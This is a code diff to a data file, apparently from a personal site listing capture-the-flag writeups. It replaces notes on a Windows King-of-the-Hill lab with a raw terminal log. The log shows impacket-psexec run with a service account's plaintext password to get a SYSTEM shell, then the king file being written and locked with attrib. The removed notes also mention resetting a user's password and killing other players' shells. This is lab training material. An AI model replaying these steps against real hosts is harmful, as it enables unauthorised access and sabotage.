@@ -3184,27 +3184,41 @@ C:\Windows\system32>`,
           title: "Offline",
           desc: "Domain-joined Windows KoTH: psexec in as a service account, then rotated through creds to lock down king.txt with attrib/icacls.",
           tags: ["Windows", "AD", "KoTH"],
-          log: String.raw`can go straight to system with psexec.py kingofthe.domain/svc_robotarmy:robots@<ip>
+          log: String.raw`┌──(root㉿kali)-[/home/kali]
+└─# impacket-psexec kingofthe.domain/svc_robotarmy:robots@10.10.246.22
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
 
-ssh: [REDACTED]
+[*] Requesting shares on 10.10.246.22.....
+[*] Found writable share ADMIN$
+[*] Uploading file ZIiylAZq.exe
+[*] Opening SVCManager on 10.10.246.22.....
+[*] Creating service LLsP on 10.10.246.22.....
+[*] Starting service LLsP.....
+[!] Press help for extra shell commands
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
 
-scara:[REDACTED]
+C:\Windows\system32> echo 0x7f3a > C:\Users\Administrator\king-server\king.txt
+ 
+C:\Windows\system32> cd ..
+ 
+C:\Windows> cd ..
+ 
+C:\> cd Users\Administrator\king-server\king.txt
+The directory name is invalid.
+ 
+C:\> cd \Users\Administrator\king-server\king.txt
+The directory name is invalid.
 
-toast:[REDACTED]
-
-mykull:[REDACTED]
-
-fed:[REDACTED]
-
-king.txt, under Administrator/king-server/, can be made immutable with the attrib +r king.txt command.
-note the icacls command could also be used to mess with permissions. can use takeown /f .\king.txt as a quick recover if someone else has taken over the file
-
-do the following to change the password
-net user svc_robotarmy sdfsjkfskkjiouuiyeruiysdf
-[establish a russh shell]
-taskkill /f /pid powershell.exe
-taskkill /f /pid cmd.exe
-Number of flags: 8, (Flags are redacted cause of thm spoiler policy)`,
+C:\> cd Users
+ 
+C:\Users> cd Administrator
+ 
+C:\Users\Administrator> cd king-server
+ 
+C:\Users\Administrator\king-server> attrib +r king.txt
+ 
+C:\Users\Administrator\king-server>`,
         },
         {
           title: "Panda",
